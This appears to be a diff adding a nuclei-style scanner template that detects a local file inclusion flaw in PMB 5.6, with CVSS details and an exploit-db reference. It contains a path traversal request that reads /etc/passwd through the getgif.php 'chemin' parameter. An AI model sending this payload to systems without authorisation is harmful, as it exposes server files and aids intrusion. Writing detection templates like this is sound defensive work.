@@ -1,0 +1,31 @@
+id: pmb-local-file-disclosure
+name: PMB 5.6 - Local File Inclusion
+author: dhiyaneshDk
+severity: high
+description: PMB 5.6 is vulnerable to local file inclusion.
+tags:
+- lfi
+- pmb
+- edb
+- vuln
+- nuclei
+references:
+- https://www.exploit-db.com/exploits/49054
+info:
+  cwe-id: CWE-22
+  cvss-score: 7.5
+  cvss-metrics: CVSS:3.0/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:N/A:N
+  imported-from: nuclei
+requests:
+- method: GET
+  path:
+  - /pmb/opac_css/getgif.php?chemin=../../../../../../etc/passwd&nomgif=4Bbc
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: regex
+    regex:
+    - (?-ms:root:.*:0:0:)
+  - type: status
+    status:
+    - 200
